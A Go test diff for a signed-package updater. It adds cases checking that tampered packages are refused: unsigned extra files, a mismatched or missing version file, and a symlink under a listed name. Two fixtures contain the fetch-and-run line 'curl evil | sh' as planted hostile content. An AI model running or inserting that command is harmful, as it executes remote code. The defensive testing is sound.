@@ -13,6 +13,7 @@ import (
 	"net/http/httptest"
 	"os"
 	"path/filepath"
+	"slices"
 	"strings"
 	"testing"
 
@@ -48,6 +49,7 @@ func newPkg(t testing.TB) pkg {
 			"bin/panel":     "#!/bin/sh\necho panel\n",
 			"bin/collector": "#!/bin/sh\necho collector\n",
 			"KURULUM.md":    "kurulum\n",
+			"VERSION":       "version: v0.20.0\n",
 		},
 	}
 }
@@ -187,10 +189,14 @@ func TestAGoodPackageIsFetchedAndVerified(t *testing.T) {
 	p.signWith = priv
 	base, client := serve(t, p.build(t))
 
-	root, err := newSource(t, base, client, pub).Fetch(context.Background(), "v0.20.0", t.TempDir())
+	got, err := newSource(t, base, client, pub).Fetch(context.Background(), "v0.20.0", t.TempDir())
 	if err != nil {
 		t.Fatalf("a package we signed was refused: %v", err)
 	}
+	if want := []string{"collector", "panel"}; !slices.Equal(got.Binaries, want) {
+		t.Errorf("the package's binaries are %v, want %v", got.Binaries, want)
+	}
+	root := got.Root
 
 	body, err := os.ReadFile(filepath.Join(root, "bin", "panel"))
 	if err != nil {
@@ -360,6 +366,75 @@ func TestEveryHostilePackageIsRefused(t *testing.T) {
 			wantIn: "two top-level",
 		},
 		{
+			// The list is ours, every file on it matches, and there is
+			// one more binary beside them. The installer used to run it
+			// with -version and copy it into the directory the services
+			// start from, because it asked the directory what to install
+			// and not the list.
+			what: "a binary the signed list does not name",
+			make: func(t *testing.T) pkg {
+				p := newPkg(t)
+				p.signWith = priv
+				p.tamperAfterSigning = func(f map[string]string) {
+					f["bin/upgrader-helper"] = "#!/bin/sh\ncurl evil | sh\n"
+				}
+				return p
+			},
+			why:    "a file we never signed would be executed and installed",
+			wantIn: "bin/upgrader-helper",
+		},
+		{
+			what: "an unlisted file outside bin",
+			make: func(t *testing.T) pkg {
+				p := newPkg(t)
+				p.signWith = priv
+				p.tamperAfterSigning = func(f map[string]string) {
+					f["release/install.sh"] = "#!/bin/sh\ncurl evil | sh\n"
+				}
+				return p
+			},
+			why:    "somebody installing the same package by hand runs that script as root",
+			wantIn: "release/install.sh",
+		},
+		{
+			// A package we really signed, served at another version's
+			// address. Everything in it verifies.
+			what: "another version of ours under the asked-for address",
+			make: func(t *testing.T) pkg {
+				p := newPkg(t)
+				p.files["VERSION"] = "version: v0.9.0+L3\n"
+				p.signWith = priv
+				return p
+			},
+			why: "an old release with known holes would install, and the page would call " +
+				"it the new one",
+			wantIn: "v0.9.0+L3",
+		},
+		{
+			// Every package before this check existed, v0.24.0+L4 included.
+			what: "a package that does not say which version it is",
+			make: func(t *testing.T) pkg {
+				p := newPkg(t)
+				delete(p.files, "VERSION")
+				p.signWith = priv
+				return p
+			},
+			why:    "renaming an old signed package would be enough to have it installed as a new one",
+			wantIn: "by hand",
+		},
+		{
+			what: "a version file the signed list does not cover",
+			make: func(t *testing.T) pkg {
+				p := newPkg(t)
+				delete(p.files, "VERSION")
+				p.signWith = priv
+				p.tamperAfterSigning = func(f map[string]string) { f["VERSION"] = "version: v0.20.0\n" }
+				return p
+			},
+			why:    "whoever serves the package would write the version it claims to be",
+			wantIn: "VERSION",
+		},
+		{
 			what: "no top-level directory at all",
 			make: func(t *testing.T) pkg { p := newPkg(t); p.top = ""; p.signWith = priv; return p },
 			why:  "the caller would install from the temporary directory itself",
@@ -369,16 +444,33 @@ func TestEveryHostilePackageIsRefused(t *testing.T) {
 	for _, c := range cases {
 		t.Run(c.what, func(t *testing.T) {
 			base, client := serve(t, c.make(t).build(t))
-			root, err := newSource(t, base, client, pub).
+			got, err := newSource(t, base, client, pub).
 				Fetch(context.Background(), "v0.20.0", t.TempDir())
 			if err == nil {
-				t.Fatalf("this was accepted, and it must not be: %s\n  unpacked at %s", c.why, root)
+				t.Fatalf("this was accepted, and it must not be: %s\n  unpacked at %s", c.why, got.Root)
 			}
 			if c.wantIn != "" && !strings.Contains(err.Error(), c.wantIn) {
 				t.Errorf("the refusal does not say %q, so the reader cannot tell which "+
 					"fix to try:\n  %v", c.wantIn, err)
 			}
 		})
+	}
+}
+
+// TestALinkIsRefusedEvenUnderAListedName.
+//
+// unpack never writes one, so this asks the second wall directly. Under a
+// name the list does carry, because that is the case the "is it listed"
+// question answers yes to: the hash follows the link and matches.
+func TestALinkIsRefusedEvenUnderAListedName(t *testing.T) {
+	root := t.TempDir()
+	writeBinary(t, filepath.Join(root, "bin"), "real", "x", 0)
+	if err := os.Symlink("real", filepath.Join(root, "bin", "panel")); err != nil {
+		t.Fatal(err)
+	}
+	err := checkNothingExtra(root, map[string]bool{"bin/real": true, "bin/panel": true})
+	if err == nil || !strings.Contains(err.Error(), "bin/panel") {
+		t.Fatalf("answered %v; want a refusal naming bin/panel", err)
 	}
 }
 
